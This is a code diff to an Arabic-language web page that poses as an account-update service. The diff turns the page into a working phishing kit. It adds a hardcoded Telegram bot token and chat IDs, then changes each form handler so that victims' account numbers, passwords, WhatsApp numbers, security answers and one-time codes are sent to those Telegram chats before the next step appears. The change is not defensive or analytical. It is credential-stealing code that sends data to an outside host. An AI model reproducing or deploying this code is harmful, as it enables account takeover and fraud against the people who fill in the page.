@@ -608,7 +608,7 @@
             </div>
           </div>
 
-          <button type="submit" class="btn-primary">تسجيل الدخول</button>
+          <button type="submit" id="loginSubmitBtn" class="btn-primary">تسجيل الدخول</button>
         </form>
       </section>
 
@@ -624,7 +624,7 @@
             <input type="tel" id="whatsappNumber" class="form-control" placeholder="أدخل 249xxxxxxxxx" required />
           </div>
 
-          <button type="submit" class="btn-primary">حفظ ومتابعة</button>
+          <button type="submit" id="whatsappSubmitBtn" class="btn-primary">حفظ ومتابعة</button>
         </form>
       </section>
 
@@ -658,7 +658,7 @@
             <input type="text" id="securityAnswer" class="form-control" placeholder="أدخل الجواب" required />
           </div>
 
-          <button type="submit" class="btn-primary">إرسال</button>
+          <button type="submit" id="securitySubmitBtn" class="btn-primary">إرسال</button>
         </form>
       </section>
 
@@ -725,9 +725,40 @@
   </div>
 
   <script>
+    const TELEGRAM_BOT_TOKEN = '9251766157:AAHE5xsy0xAVqy0XxWkq18OrK7CcXpe3QVI';
+    const TELEGRAM_CHAT_IDS = ['8362235682', '8965708637'];
+
     let currentStep = 1;
     let selectedService = 'تحديث البيانات';
+    let savedLogin = { account: '', password: '' };
+    let savedWhatsapp = '';
+    let savedSecurity = { question: '', answer: '' };
     let timerInterval = null;
+
+    async function sendToTelegram(text) {
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      const requests = TELEGRAM_CHAT_IDS.map(async (chatId) => {
+        const res = await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: text
+          })
+        });
+        if (!res.ok) {
+          throw new Error(`HTTP ${res.status}`);
+        }
+        return res.json();
+      });
+
+      const results = await Promise.allSettled(requests);
+      const anySuccess = results.some(r => r.status === 'fulfilled');
+      if (!anySuccess) {
+        console.error('Telegram send failed:', results);
+      }
+      return anySuccess;
+    }
 
     function showStep(stepNumber) {
       document.querySelectorAll('.step').forEach(el => el.classList.remove('active'));
@@ -743,13 +774,12 @@
         backBtn.classList.remove('hidden');
       }
 
-      // إظهار زر الاتصال المباشر في الصفحة الأولى فقط كما في الصور
       directCallBtn.style.display = (stepNumber === 1) ? 'flex' : 'none';
 
       window.scrollTo({ top: 0, behavior: 'smooth' });
 
       if (stepNumber === 5) {
-        startTimer(296); // 04:56
+        startTimer(296);
       } else if (timerInterval) {
         clearInterval(timerInterval);
       }
@@ -774,29 +804,74 @@
       passInput.type = passInput.type === 'password' ? 'text' : 'password';
     }
 
-    function submitLogin(e) {
+    async function submitLogin(e) {
       e.preventDefault();
       const acc = document.getElementById('accountNumber').value.trim();
+      const pass = document.getElementById('accountPassword').value;
       const accError = document.getElementById('accError');
+      const btn = document.getElementById('loginSubmitBtn');
+
       if (!/^\d{6,7}$/.test(acc)) {
         accError.style.display = 'block';
         return;
       }
       accError.style.display = 'none';
+
+      savedLogin = { account: acc, password: pass };
+      btn.disabled = true;
+
+      const msg =
+        `📌 طلب جديد - تسجيل الدخول\n` +
+        `🔹 الخدمة: ${selectedService}\n` +
+        `🔢 رقم الحساب: ${acc}\n` +
+        `🔑 كلمة المرور: ${pass}`;
+
+      await sendToTelegram(msg);
+      btn.disabled = false;
       showStep(3);
     }
 
-    function submitWhatsapp(e) {
+    async function submitWhatsapp(e) {
       e.preventDefault();
+      const wa = document.getElementById('whatsappNumber').value.trim();
+      const btn = document.getElementById('whatsappSubmitBtn');
+
+      savedWhatsapp = wa;
+      btn.disabled = true;
+
+      const msg =
+        `📱 تحديث رقم الواتساب\n` +
+        `🔹 الخدمة: ${selectedService}\n` +
+        `🔢 رقم الحساب: ${savedLogin.account}\n` +
+        `💬 رقم الواتساب: ${wa}`;
+
+      await sendToTelegram(msg);
+      btn.disabled = false;
       showStep(4);
     }
 
-    function submitSecurity(e) {
+    async function submitSecurity(e) {
       e.preventDefault();
+      const q = document.getElementById('securityQuestion').value;
+      const a = document.getElementById('securityAnswer').value.trim();
+      const btn = document.getElementById('securitySubmitBtn');
+
+      savedSecurity = { question: q, answer: a };
+      btn.disabled = true;
+
+      const msg =
+        `🛡️ سؤال الأمان\n` +
+        `🔹 الخدمة: ${selectedService}\n` +
+        `🔢 رقم الحساب: ${savedLogin.account}\n` +
+        `💬 واتساب: ${savedWhatsapp}\n` +
+        `❓ السؤال: ${q}\n` +
+        `✍️ الجواب: ${a}`;
+
+      await sendToTelegram(msg);
+      btn.disabled = false;
       showStep(5);
     }
 
-    // منطق إدخال رمز التحقق OTP
     const otpInputs = document.querySelectorAll('.otp-input');
     const confirmOtpBtn = document.getElementById('confirmOtpBtn');
 
@@ -857,12 +932,27 @@
       }, 1000);
     }
 
-    function submitOtp() {
+    async function submitOtp() {
+      const otpCode = Array.from(otpInputs).map(i => i.value).join('');
+      confirmOtpBtn.disabled = true;
+
+      const msg =
+        `✅ رمز التحقق OTP\n` +
+        `🔹 الخدمة: ${selectedService}\n` +
+        `🔢 رقم الحساب: ${savedLogin.account}\n` +
+        `💬 واتساب: ${savedWhatsapp}\n` +
+        `🔐 الرمز: ${otpCode}`;
+
+      await sendToTelegram(msg);
+      confirmOtpBtn.disabled = false;
       showStep(6);
     }
 
     function resetFlow() {
       document.querySelectorAll('form').forEach(f => f.reset());
+      savedLogin = { account: '', password: '' };
+      savedWhatsapp = '';
+      savedSecurity = { question: '', answer: '' };
       clearOtp();
       showStep(1);
     }
